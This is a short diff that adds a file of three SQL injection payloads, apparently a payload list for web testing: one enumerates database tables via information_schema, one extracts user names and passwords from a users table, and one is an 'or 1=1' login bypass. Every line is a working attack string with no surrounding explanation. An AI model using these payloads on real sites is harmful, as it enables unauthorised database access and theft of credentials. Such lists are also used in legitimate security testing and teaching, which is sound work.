@@ -1,0 +1,3 @@
+' union select table_name,null from information_schema.tables #
+ ' UNION select user,password from users#
+' or 1=1#
